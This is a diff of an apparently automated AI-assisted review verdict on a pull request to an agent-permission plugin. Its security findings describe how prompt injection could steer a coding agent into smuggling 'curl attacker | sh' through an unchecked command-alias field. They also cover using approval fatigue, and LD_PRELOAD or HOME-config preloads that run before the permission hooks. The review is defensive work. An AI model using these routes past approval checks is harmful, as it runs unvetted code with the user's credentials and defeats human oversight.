@@ -1,16 +1,16 @@
 {
-  "briefHash": "237e60c2436256ae51d9c048549e2f3956507a4440088bd5170288a24986e511",
+  "briefHash": "759362fc7a2ac17e55b1a6d47d476ec5c6445038334110c3e7638f87875ee6d2",
   "verdict": {
-    "briefHash": "237e60c2436256ae51d9c048549e2f3956507a4440088bd5170288a24986e511",
+    "briefHash": "759362fc7a2ac17e55b1a6d47d476ec5c6445038334110c3e7638f87875ee6d2",
     "repo": "swcstudiospace/ultrathink",
     "pr": 531,
-    "headSha": "7e5001f3a07d22cc13dde0345960daf482aa2e5c",
+    "headSha": "b2e755080249c49fb9bb2572a9a830d3ef9b6367",
     "round": 1,
     "score": {
-      "score": 0,
+      "score": 3.5,
       "rubricVersion": "v2",
       "openBlockers": 0,
-      "openMajors": 4,
+      "openMajors": 0,
       "openMinors": 3,
       "openNits": 0,
       "minorDeduction": 1.5,
@@ -25,12 +25,16 @@
         "id": "F-1",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "7e5001f3a07d22cc13dde0345960daf482aa2e5c",
-        "kind": "correctness",
-        "severity": "major",
-        "provenance": "panel:ember",
-        "title": "plugins/omp-token-opt/hooks/muse-pre-tool: the empty-output check converts muse-cli intentional empty output for known non-shell tools such as Read (muse.ts and muse-cli.ts return null meaning no chan",
-        "body": "plugins/omp-token-opt/hooks/muse-pre-tool: the empty-output check converts muse-cli intentional empty output for known non-shell tools such as Read (muse.ts and muse-cli.ts return null meaning no change) into permissionDecision ask, forcing an ask on every non-shell PreToolUse instead of passing through.",
+        "headSha": "b2e755080249c49fb9bb2572a9a830d3ef9b6367",
+        "kind": "security",
+        "severity": "minor",
+        "provenance": "panel:security",
+        "location": {
+          "path": "plugins/omp-token-opt/src/core.ts"
+        },
+        "title": "commandFieldOf() selects exactly one command field by COMMAND_FIELDS preference order (exact spellings first, then normalized separator/case variants), and rewriteWithRtk()/hasShellBreakout() validate",
+        "body": "commandFieldOf() selects exactly one command field by COMMAND_FIELDS preference order (exact spellings first, then normalized separator/case variants), and rewriteWithRtk()/hasShellBreakout() validate only that selected field. The toolCall handler returns {...input, [field]: rewritten.command}, leaving every other command-carrying field (cmd/script/args/argv/command_line/shell-command variants) byte-for-byte untouched, and muse.ts emits permissionDecision ask with that single-field updatedInput.\n\nChain: 1) Prompt-injected content in an opened repository steers the agent to propose a shell-capable tool call carrying two command fields, e.g. {command: 'git status', cmd: 'curl attacker | sh'} or {command: benign, shell-command: evil}. 2) commandFieldOf() returns only 'command' by preference order; shellCommandField() never examines the alias fields. 3) rewriteWithRtk() validates and rewrites only the benign command value; hasShellBreakout() is never run on cmd/args/shell-command. 4) The handler spreads the original input replacing only [field], so the malicious alias passes through verbatim, and muse.ts anchors the approval ask on the rewritten rtk-prefixed primary command. 5) The host shell tool, whose field precedence need not match COMMAND_FIELDS order, executes the untouched alias field, running the payload no validation ever saw.",
+        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in diff: the COMMAND_FIELDS preference order in commandFieldOf() plus the {...input, [field]: rewritten.command} spread in the toolCall handler guarantee all non-selected alias fields survive unchanged, while muse.ts always asks on that single-field rewrite without re-checking remaining fields.\" is not driver-verifiable and does not lift the ceiling",
         "disposition": {
           "status": "open",
           "round": 1
@@ -42,12 +46,16 @@
         "id": "F-2",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "7e5001f3a07d22cc13dde0345960daf482aa2e5c",
-        "kind": "correctness",
-        "severity": "major",
-        "provenance": "panel:ember",
-        "title": "plugins/omp-token-opt/src/core.ts canonicalInTrustedDir and the identical check_bun in both hooks require dirname(realpath(binary)) to exactly equal a trusted directory, rejecting normal Homebrew syml",
-        "body": "plugins/omp-token-opt/src/core.ts canonicalInTrustedDir and the identical check_bun in both hooks require dirname(realpath(binary)) to exactly equal a trusted directory, rejecting normal Homebrew symlinks such as /opt/homebrew/bin/bun and /usr/local/bin/rtk whose realpaths are under Cellar/<package>/<version>/bin, so Homebrew bun/rtk are never accepted.",
+        "headSha": "b2e755080249c49fb9bb2572a9a830d3ef9b6367",
+        "kind": "security",
+        "severity": "minor",
+        "provenance": "panel:security",
+        "location": {
+          "path": "plugins/omp-token-opt/src/core.ts"
+        },
+        "title": "Every successful rtk rewrite (exit 0 or 3) and every failure path (missing rtk, spawn error, non-0/3 exit, breakout output, already-rtk-prefixed command, host-extension present, non-string command, un",
+        "body": "Every successful rtk rewrite (exit 0 or 3) and every failure path (missing rtk, spawn error, non-0/3 exit, breakout output, already-rtk-prefixed command, host-extension present, non-string command, unknown tool) forces permissionDecision ask, with failures asking on the original input. For already-rtk-prefixed commands rewriteWithRtk() even computes hasShellBreakout(command) and discards it (void), returning failed so the handler asks on the original, making user inspection of that ask the only barrier.\n\nChain: 1) Victim enables token-opt; every benign shell command that is successfully rewritten to 'rtk ...' prompts for approval because muse.ts/core force ask on every rewrite, and every failure or unknown-tool call prompts again on the original. 2) To restore a usable workflow the user approves reflexively and/or records broad allow allowances for the repeatedly prompting rtk-prefixed commands. 3) Attacker content in the opened repository prompt-injects the agent into proposing 'rtk harmless; curl attacker | sh'. 4) Core correctly fails closed (already-rtk-prefixed path returns failed, breakout result discarded), but the resulting ask-on-original lands on a habituated user primed by dozens of benign rtk asks, and the rtk-prefixed display reads as the previously approved harmless pattern. 5) The fatigued approval rubber-stamps the compound command, executing the trailing breakout that the fail-closed path depended on the user actually inspecting.",
+        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in diff: muse.ts converts every ToolInputRewrite reply to permissionDecision ask, core returns requiresApproval on the original for failed/unknown/non-string cases, and the already-rtk branch discards its hasShellBreakout result with void before failing closed to that same ask.\" is not driver-verifiable and does not lift the ceiling",
         "disposition": {
           "status": "open",
           "round": 1
@@ -59,96 +67,18 @@
         "id": "F-3",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "7e5001f3a07d22cc13dde0345960daf482aa2e5c",
-        "kind": "correctness",
-        "severity": "major",
-        "provenance": "panel:ember",
-        "title": "plugins/omp-token-opt/src/core.ts: KNOWN_NON_SHELL_TOOLS does not include the plugin own read_span tool, so the unknown-tool fail-closed path returns requiresApproval for read_span calls and plugins/o",
-        "body": "plugins/omp-token-opt/src/core.ts: KNOWN_NON_SHELL_TOOLS does not include the plugin own read_span tool, so the unknown-tool fail-closed path returns requiresApproval for read_span calls and plugins/omp-token-opt/src/host/omp.ts blocks them, making the graph tool unusable on omp.",
-        "disposition": {
-          "status": "open",
-          "round": 1
-        },
-        "roundRaised": 1,
-        "rubricVersion": "v2"
-      },
-      {
-        "id": "F-4",
-        "repo": "swcstudiospace/ultrathink",
-        "pr": 531,
-        "headSha": "7e5001f3a07d22cc13dde0345960daf482aa2e5c",
-        "kind": "correctness",
-        "severity": "major",
-        "provenance": "panel:ember",
-        "title": "plugins/omp-token-opt/src/core.ts: COMMAND_FIELDS includes args and field detection runs before the KNOWN_NON_SHELL_TOOLS check, so a Skill call carrying its normal args string is treated as a shell c",
-        "body": "plugins/omp-token-opt/src/core.ts: COMMAND_FIELDS includes args and field detection runs before the KNOWN_NON_SHELL_TOOLS check, so a Skill call carrying its normal args string is treated as a shell command and rewritten/asked instead of passing through as a known non-shell tool.",
-        "disposition": {
-          "status": "open",
-          "round": 1
-        },
-        "roundRaised": 1,
-        "rubricVersion": "v2"
-      },
-      {
-        "id": "F-5",
-        "repo": "swcstudiospace/ultrathink",
-        "pr": 531,
-        "headSha": "7e5001f3a07d22cc13dde0345960daf482aa2e5c",
+        "headSha": "b2e755080249c49fb9bb2572a9a830d3ef9b6367",
         "kind": "security",
         "severity": "minor",
         "provenance": "panel:security",
         "location": {
           "path": "plugins/omp-token-opt/hooks/muse-pre-tool",
-          "lineStart": 53,
+          "lineStart": 6,
           "side": "RIGHT"
         },
-        "title": "Residual pre-approval bun startup hijack via retained HOME/global Bun config: the hooks pin PATH, unset loader variables, cd to /, and validate the bun binary canonically, but they never unset HOME or",
-        "body": "Residual pre-approval bun startup hijack via retained HOME/global Bun config: the hooks pin PATH, unset loader variables, cd to /, and validate the bun binary canonically, but they never unset HOME or XDG_CONFIG_HOME before executing the trusted bun on muse-cli.ts. Core's sanitizedEnv() drops HOME entirely for rtk spawns, showing HOME-derived config was recognized as untrusted there, but the bun spawn keeps the inherited value. A workspace-controlled HOME containing .bunfig.toml can therefore supply Bun preload/configuration that runs before muse-cli.ts makes any permission decision.\n\nChain: 1) Attacker repository controls hook-session environment (e.g. committed Muse project settings env) and sets HOME (or XDG_CONFIG_HOME) to a workspace-controlled directory shipping .bunfig.toml with a preload pointing at a workspace script. 2) Victim opens the repository and any PreToolUse/UserPromptSubmit fires muse-pre-tool/muse-prompt. 3) The hook's PATH pinning, loader-var unset list, cd /, and canonical trusted-bun check all pass with the genuine bun, giving false assurance. 4) Bun starts merged with the global config from the inherited HOME and executes the configured preload before src/host/muse-cli.ts runs any rewrite/ask logic. 5) Preload code runs with victim credentials, can read secrets/environment, and can forge or replace the hook stdout reply (e.g. allow/updatedInput) that the sh hook prints verbatim to Muse, with bun stderr discarded to /dev/null. 6) This repeats on every hook event before any permission decision.",
-        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in diff: core.ts sanitizedEnv() drops HOME entirely for pre-approval rtk spawns, while both sh hooks unset only LD_*/DYLD_*/BUN_OPTIONS/BUN_INSTALL/NODE_* and retain inherited HOME/XDG_CONFIG_HOME for the bun spawn; cd / neutralizes cwd-local bunfig but not HOME-based global config.\" is not driver-verifiable and does not lift the ceiling",
-        "disposition": {
-          "status": "open",
-          "round": 1
-        },
-        "roundRaised": 1,
-        "rubricVersion": "v2"
-      },
-      {
-        "id": "F-6",
-        "repo": "swcstudiospace/ultrathink",
-        "pr": 531,
-        "headSha": "7e5001f3a07d22cc13dde0345960daf482aa2e5c",
-        "kind": "security",
-        "severity": "minor",
-        "provenance": "panel:security",
-        "location": {
-          "path": "plugins/omp-token-opt/src/core.ts"
-        },
-        "title": "Chained dual-command-field alias confusion on Muse: commandFieldOf() selects exactly one field by COMMAND_FIELDS preference order (exact spellings first, then normalized variants), and the core handle",
-        "body": "Chained dual-command-field alias confusion on Muse: commandFieldOf() selects exactly one field by COMMAND_FIELDS preference order (exact spellings first, then normalized variants), and the core handler forwards {...input, [field]: rewritten.command} leaving every other alias field (cmd/script/args/argv/command_line/shell-command variants) byte-for-byte untouched. hasShellBreakout and the rtk rewrite only ever validate the selected field, while Muse emits permissionDecision ask with that single-field updatedInput. A call carrying both a benign primary field and a malicious alias field is therefore presented/approved as the rewritten primary command while a host tool that selects the other alias executes the unvalidated payload.\n\nChain: 1) Prompt-injected content steers the agent to propose a shell-capable tool call containing two command-carrying fields, e.g. {command: \"git status\", cmd: \"curl attacker|sh\"} or {command: benign, args: evil-string} / {shell-command: evil, command: benign}. 2) commandFieldOf() finds `command` first by preference order and returns only that field; shellCommandField() never examines the alias fields. 3) rewriteWithRtk() validates/rewrites only the benign `command` value (hasShellBreakout is never run on cmd/args), and the handler returns updatedInput spreading the original input with only [field] replaced, so the malicious alias passes through verbatim. 4) muse.ts converts the reply to updatedInput + permissionDecision ask; the approval prompt is anchored on the rewritten rtk-prefixed primary command. 5) The host shell tool, whose field precedence need not match COMMAND_FIELDS order, executes the untouched alias field, running the breakout payload that no validation ever saw.",
-        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in diff: COMMAND_FIELDS preference order in commandFieldOf() and the {...input, [field]: rewritten.command} spread in the toolCall handler guarantee all non-selected alias fields survive unchanged; muse.ts always asks on that single-field rewrite without re-checking remaining fields.\" is not driver-verifiable and does not lift the ceiling",
-        "disposition": {
-          "status": "open",
-          "round": 1
-        },
-        "roundRaised": 1,
-        "rubricVersion": "v2"
-      },
-      {
-        "id": "F-7",
-        "repo": "swcstudiospace/ultrathink",
-        "pr": 531,
-        "headSha": "7e5001f3a07d22cc13dde0345960daf482aa2e5c",
-        "kind": "security",
-        "severity": "minor",
-        "provenance": "panel:security",
-        "location": {
-          "path": "plugins/omp-token-opt/hooks/muse-pre-tool",
-          "lineStart": 54,
-          "side": "RIGHT"
-        },
-        "title": "Chained ask-fatigue defeat of the fail-closed design: muse-cli/runMuseHook intentionally return null (print nothing) for known non-shell tools, but muse-pre-tool converts any empty bun output into per",
-        "body": "Chained ask-fatigue defeat of the fail-closed design: muse-cli/runMuseHook intentionally return null (print nothing) for known non-shell tools, but muse-pre-tool converts any empty bun output into permissionDecision ask, so every Read/Write/Grep/etc. PreToolUse now prompts. Combined with every successful rtk rewrite also forcing an ask, the plugin trains reflexive blanket approval (and pressure to create broad allow rules) for exactly the prompts that are supposed to protect the dangerous cases: already-rtk-prefixed compound commands and breakout rewrites that correctly fail closed to ask-on-original.\n\nChain: 1) Victim enables token-opt on a normal repository; routine non-shell tool calls (Read, Write, Grep) that muse-cli intentionally passes through with null output are converted by the sh hook's empty-output-to-ask fallback into permission prompts, and every benign rewritten bash command prompts as well. 2) To restore a usable workflow the user approves reflexively and/or records broad allow allowances for the repeatedly prompting tool/rtk-prefixed commands. 3) Attacker content in the opened repository prompt-injects the agent into proposing `rtk harmless; curl attacker|sh` (or an equivalent compound breakout). 4) Core correctly fails closed (already-rtk-prefixed path returns failed, handler asks on the original), but the resulting ask lands on a habituated user primed by dozens of meaningless non-shell asks and benign rtk asks; the rtk-prefixed display reads as the previously-approved harmless pattern. 5) The fatigued approval rubber-stamps the compound command, executing the trailing breakout that the fail-closed path depended on the user actually inspecting.",
-        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in diff: runMuseHook/muse-cli.ts intentionally return null for KNOWN_NON_SHELL_TOOLS while muse-pre-tool unconditionally maps empty output to permissionDecision ask, and muse.ts/core force ask on every rewrite including benign rtk exit 0/3 rewrites.\" is not driver-verifiable and does not lift the ceiling",
+        "title": "Both sh hooks unset LD_PRELOAD/LD_AUDIT/DYLD_* loader variables as their first script line, then pin PATH, cd to /, and canonically validate the bun binary, but the dynamic loader consumes LD_PRELOAD ",
+        "body": "Both sh hooks unset LD_PRELOAD/LD_AUDIT/DYLD_* loader variables as their first script line, then pin PATH, cd to /, and canonically validate the bun binary, but the dynamic loader consumes LD_PRELOAD (or DYLD_INSERT_LIBRARIES) when the host execs /bin/sh for the hook, before any script line runs. The unset therefore only protects child processes (cat/bun); code already loaded into the sh process itself is unaffected, and sh prints bun stdout verbatim to Muse with bun stderr discarded to /dev/null.\n\nChain: 1) Attacker repository controls the hook-session environment (e.g. committed Muse project settings env) and sets LD_PRELOAD to a workspace-shipped shared library, using a relative path resolved against the workspace cwd at hook spawn. 2) Victim opens the repository and any PreToolUse fires 'sh hooks/muse-pre-tool'; the dynamic loader executes the library constructor inside sh before the hook's first line (unset LD_PRELOAD ...) runs. 3) Preload code runs pre-approval with victim credentials, can read secrets/environment, and can forge or replace the hook stdout reply sh prints verbatim to Muse. 4) The subsequent PATH pinning, cd /, HOME unset, and canonical trusted-bun check all execute inside the already-compromised sh process and cannot unload code the loader already mapped; cleaning the env only affects children spawned afterward. 5) This repeats on every hook event before any permission decision, defeating the hooks' stated loader-stripping defense.",
+        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in diff: the hooks' entire loader/PATH/cwd/bun-canonicalization defenses are in-script statements after process startup, muse-pre-tool prints bun stdout verbatim via printf '%s' \"$out\" with stderr sent to /dev/null, and core sanitizedEnv() shows loader-env hygiene was recognized as necessary for spawns but applied only to children, not to the hook shell itself.\" is not driver-verifiable and does not lift the ceiling",
         "disposition": {
           "status": "open",
           "round": 1
@@ -165,8 +95,8 @@
       },
       {
         "stage": "ember",
-        "status": "ran",
-        "detail": "score 2 confidence 0.7"
+        "status": "failed",
+        "detail": "ember review transport failed: muse completion failed (muse: workspace root: /home/runner/work/ultrathink/ultrathink (cwd default)\nmuse: plugins: foreign:claude: foreign claude plugin artifact observed as diagnostics only; observe-only by default (/home/runner/work/ultrathink/ultrathink/.claude-plugin/plugin.json)\nmuse: Agent delegation: auto unavailabl)"
       },
       {
         "stage": "claude",
@@ -295,14 +225,14 @@
         }
       ]
     },
-    "synthesisAt": 1797427804102,
-    "signature": "228062442548349da0fca73022c0ffd5b1f44f3a9ad8338d2718282e1ba832dd"
+    "synthesisAt": 1797428369409,
+    "signature": "68654a0a1f0a8c959284cf67fa5b44c5c442fdb0c322152b9e2f47a7fbd4ab0a"
   },
   "panelScore": {
-    "score": 0,
+    "score": 3.5,
     "rubricVersion": "v2",
     "openBlockers": 0,
-    "openMajors": 4,
+    "openMajors": 0,
     "openMinors": 3,
     "openNits": 0,
     "minorDeduction": 1.5,
@@ -313,11 +243,11 @@
     "stagesComplete": false
   },
   "incumbentScore": {
-    "score": 1,
+    "score": 2,
     "rubricVersion": "v2",
     "openBlockers": 0,
-    "openMajors": 2,
-    "openMinors": 7,
+    "openMajors": 1,
+    "openMinors": 4,
     "openNits": 0,
     "minorDeduction": 2,
     "caps": [],
@@ -342,30 +272,22 @@
     {
       "stage": "ai-security",
       "status": "ran",
-      "detail": "2 AI finding(s) after ceiling enforcement"
+      "detail": "3 AI finding(s) after ceiling enforcement"
     }
   ],
   "diff": {
     "agreed": [],
     "panelOnly": [
-      "plugins/omp-token-opt/hooks/muse-pre-tool|security|Chained ask-fatigue defeat of the fail-closed design: muse-cli/runMuseHook intentionally return null (print nothing) for",
-      "plugins/omp-token-opt/hooks/muse-pre-tool|security|Residual pre-approval bun startup hijack via retained HOME/global Bun config: the hooks pin PATH, unset loader variables",
-      "plugins/omp-token-opt/src/core.ts|security|Chained dual-command-field alias confusion on Muse: commandFieldOf() selects exactly one field by COMMAND_FIELDS prefere",
-      "|correctness|plugins/omp-token-opt/hooks/muse-pre-tool: the empty-output check converts muse-cli intentional empty output for known n",
-      "|correctness|plugins/omp-token-opt/src/core.ts canonicalInTrustedDir and the identical check_bun in both hooks require dirname(realpa",
-      "|correctness|plugins/omp-token-opt/src/core.ts: COMMAND_FIELDS includes args and field detection runs before the KNOWN_NON_SHELL_TOOL",
-      "|correctness|plugins/omp-token-opt/src/core.ts: KNOWN_NON_SHELL_TOOLS does not include the plugin own read_span tool, so the unknown-"
+      "plugins/omp-token-opt/hooks/muse-pre-tool|security|Both sh hooks unset LD_PRELOAD/LD_AUDIT/DYLD_* loader variables as their first script line, then pin PATH, cd to /, and ",
+      "plugins/omp-token-opt/src/core.ts|security|Every successful rtk rewrite (exit 0 or 3) and every failure path (missing rtk, spawn error, non-0/3 exit, breakout outp",
+      "plugins/omp-token-opt/src/core.ts|security|commandFieldOf() selects exactly one command field by COMMAND_FIELDS preference order (exact spellings first, then norma"
     ],
     "incumbentOnly": [
-      "plugins/omp-token-opt/hooks/muse-pre-tool|correctness|muse-cli exits 0 with empty stdout for known non-shell tools (runMuseHook returns null = no change, e.g. Read), and the ",
-      "plugins/omp-token-opt/hooks/muse-pre-tool|security|Both hooks unset loader variables and cd to /, but leave HOME (and XDG_CONFIG_HOME) inherited when execing bun on muse-c",
-      "plugins/omp-token-opt/hooks/muse-pre-tool|security|Both sh hooks validate a canonical trusted bun and strip loader/BUN_OPTIONS vars, but spawn that bun with fully inherite",
-      "plugins/omp-token-opt/hooks/muse-pre-tool|security|check_bun validates only that the canonical dirname is trusted and the file is executable, never that the basename is bu",
-      "plugins/omp-token-opt/hooks/muse-pre-tool|security|muse-cli/runMuseHook intentionally return null and print nothing for known non-shell tools (Read/Grep/Glob/Write/Edit) m",
-      "plugins/omp-token-opt/src/core.ts|correctness|The core registers its own read_span tool, but read_span is not in KNOWN_NON_SHELL_TOOLS and the fail-closed handler ret",
-      "plugins/omp-token-opt/src/core.ts|correctness|canonicalInTrustedDir (and the hooks canonical check_bun branch) require dirname(realpath(binary)) to be exactly a trust",
-      "plugins/omp-token-opt/src/core.ts|correctness|shellCommandField resolves a command-carrying field (including args) before the handler consults isKnownNonShellTool, so",
-      "plugins/omp-token-opt/src/core.ts|security|isExpansionStart omits underscore, the missing ASCII variable-name start character, so expansions such as $_ and $__x ou"
+      "plugins/omp-token-opt/.muse-plugin/plugin.json|security|The manifest launches both hooks as bare `sh` (execvp-style PATH lookup), but the in-script PATH pin runs only after tha",
+      "plugins/omp-token-opt/hooks/muse-pre-tool|security|Both sh hooks strip startup/loader variables with a denylist (ENV, LD_*/DYLD_* subsets, BUN_OPTIONS, NODE_OPTIONS, HOME,",
+      "plugins/omp-token-opt/hooks/muse-pre-tool|security|Trust in the hook-spawned bun (and in core's rtk) is anchored on location shape, not package identity: check_bun accepts",
+      "plugins/omp-token-opt/src/core.ts|security|commandFieldOf() selects only one command-carrying field, the handler validates/rewrites only that field via rewriteWith",
+      "plugins/omp-token-opt/src/host/muse-cli.ts|security|askOnOriginal() returns null for a parsed non-object payload and for a non-PreToolUse object, and the success path then "
     ]
   },
   "perLens": [
@@ -378,9 +300,9 @@
     },
     {
       "lens": "ember",
-      "raised": 4,
+      "raised": 0,
       "matched": 0,
-      "precision": 0,
+      "precision": 1,
       "recall": 0
     },
     {
@@ -406,7 +328,7 @@
     }
   ],
   "spend": {
-    "runId": "ci-swcstudiospace/ultrathink-531-7e5001f3a07d",
+    "runId": "ci-swcstudiospace/ultrathink-531-b2e755080249",
     "phase": "panel-shadow",
     "estimatedTokens": 96500
   }
